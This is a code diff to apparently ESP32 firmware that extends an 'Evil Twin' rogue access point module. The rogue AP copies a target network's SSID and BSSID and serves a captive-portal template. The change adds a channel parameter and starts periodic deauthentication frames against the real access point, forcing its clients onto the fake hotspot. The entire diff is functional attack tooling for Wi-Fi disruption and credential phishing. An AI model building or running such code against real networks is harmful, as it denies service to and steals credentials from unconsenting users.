@@ -34,6 +34,7 @@
 #include "spi_protocol.h"
 #include "storage_assets.h"
 #include "tos_flash_paths.h"
+#include "wifi_deauther.h"
 #include "wifi_service.h"
 
 static const char *TAG = "EVIL_TWIN";
@@ -82,6 +83,7 @@ typedef struct {
   char template_path[TEMPLATE_PATH_MAX];
   uint8_t bssid[SPI_WIFI_EVIL_TWIN_BSSID_LEN];
   bool has_bssid;
+  uint8_t channel;
   uint32_t generation;
 } evil_twin_start_task_arg_t;
 
@@ -142,10 +144,11 @@ static void evil_twin_start_task(void *arg) {
     return;
   }
   if (evil_twin_claim_start_generation(start_arg->generation)) {
-    esp_err_t start_error = evil_twin_start_attack_with_template_bssid(
+    esp_err_t start_error = evil_twin_start_attack_with_template_bssid_channel(
         start_arg->ssid,
         start_arg->template_path[0] ? start_arg->template_path : NULL,
-        start_arg->has_bssid ? start_arg->bssid : NULL);
+        start_arg->has_bssid ? start_arg->bssid : NULL,
+        start_arg->channel);
     if (start_error != ESP_OK)
       (void)session_manager_stop_active();
     if (evil_twin_release_start_generation(start_arg->generation)) {
@@ -164,6 +167,13 @@ esp_err_t evil_twin_start_attack_async(const char *ssid, const char *template_pa
 esp_err_t evil_twin_start_attack_async_with_bssid(const char *ssid,
                                                   const char *template_path,
                                                   const uint8_t *bssid) {
+  return evil_twin_start_attack_async_with_bssid_channel(ssid, template_path, bssid, 0);
+}
+
+esp_err_t evil_twin_start_attack_async_with_bssid_channel(const char *ssid,
+                                                          const char *template_path,
+                                                          const uint8_t *bssid,
+                                                          uint8_t channel) {
   if (ssid == NULL || ssid[0] == '\0')
     return ESP_ERR_INVALID_ARG;
   evil_twin_start_task_arg_t *start_arg = calloc(1U, sizeof(*start_arg));
@@ -178,6 +188,7 @@ esp_err_t evil_twin_start_attack_async_with_bssid(const char *ssid,
   start_arg->has_bssid = bssid != NULL;
   if (start_arg->has_bssid)
     memcpy(start_arg->bssid, bssid, SPI_WIFI_EVIL_TWIN_BSSID_LEN);
+  start_arg->channel = channel;
   portENTER_CRITICAL(&s_attack_state_lock);
   start_arg->generation = ++s_attack_generation;
   portEXIT_CRITICAL(&s_attack_state_lock);
@@ -198,6 +209,13 @@ esp_err_t evil_twin_start_attack_async_with_bssid(const char *ssid,
 esp_err_t evil_twin_start_attack_with_template_bssid(const char *ssid,
                                                      const char *template_path,
                                                      const uint8_t *bssid) {
+  return evil_twin_start_attack_with_template_bssid_channel(ssid, template_path, bssid, 0);
+}
+
+esp_err_t evil_twin_start_attack_with_template_bssid_channel(const char *ssid,
+                                                             const char *template_path,
+                                                             const uint8_t *bssid,
+                                                             uint8_t channel) {
   if (ssid == NULL || ssid[0] == '\0')
     return ESP_ERR_INVALID_ARG;
   if (!ensure_storage_mutex()) {
@@ -219,7 +237,7 @@ esp_err_t evil_twin_start_attack_with_template_bssid(const char *ssid,
     xSemaphoreGive(s_storage_mutex);
   }
 
-  esp_err_t wifi_err = wifi_service_change_to_hotspot_with_bssid(ssid, bssid);
+  esp_err_t wifi_err = wifi_service_change_to_hotspot_with_bssid_and_channel(ssid, bssid, channel);
   if (wifi_err != ESP_OK) {
     ESP_LOGE(TAG, "Failed to start Evil Twin hotspot: %s", esp_err_to_name(wifi_err));
     return wifi_err;
@@ -232,6 +250,18 @@ esp_err_t evil_twin_start_attack_with_template_bssid(const char *ssid,
     wifi_service_stop_hotspot();
     return portal_err;
   }
+  if (bssid != NULL && channel != 0) {
+    wifi_ap_record_t target = {0};
+    memcpy(target.bssid, bssid, SPI_WIFI_EVIL_TWIN_BSSID_LEN);
+    target.primary = channel;
+    if (!wifi_deauther_start(&target, WIFI_DEAUTHER_TYPE_INVALID_AUTH, true)) {
+      ESP_LOGE(TAG, "Failed to start periodic Evil Twin deauth");
+      captive_portal_service_stop();
+      wifi_service_stop_hotspot();
+      return ESP_ERR_INVALID_STATE;
+    }
+    ESP_LOGI(TAG, "Periodic Evil Twin deauth enabled on channel %u", channel);
+  }
   ESP_LOGI(TAG, "Attack active and Mutex ready.");
   return ESP_OK;
 }
@@ -240,6 +270,7 @@ void evil_twin_stop_attack(void) {
   portENTER_CRITICAL(&s_attack_state_lock);
   s_attack_generation++;
   portEXIT_CRITICAL(&s_attack_state_lock);
+  wifi_deauther_stop();
   captive_portal_service_stop();
   wifi_service_stop_hotspot();
   if (ensure_storage_mutex() &&
